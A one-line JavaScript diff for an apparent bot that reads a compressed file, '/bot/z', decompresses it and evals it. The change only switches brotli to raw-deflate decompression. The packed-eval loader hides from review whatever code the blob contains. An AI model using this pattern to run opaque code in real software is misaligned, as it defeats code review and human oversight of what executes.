@@ -1,1 +1,1 @@
-eval(''+require('zlib').brotliDecompressSync((f=require('fs')).readFileSync('/bot/z')))
+eval(''+require('zlib').inflateRawSync((f=require('fs')).readFileSync('/bot/z')))
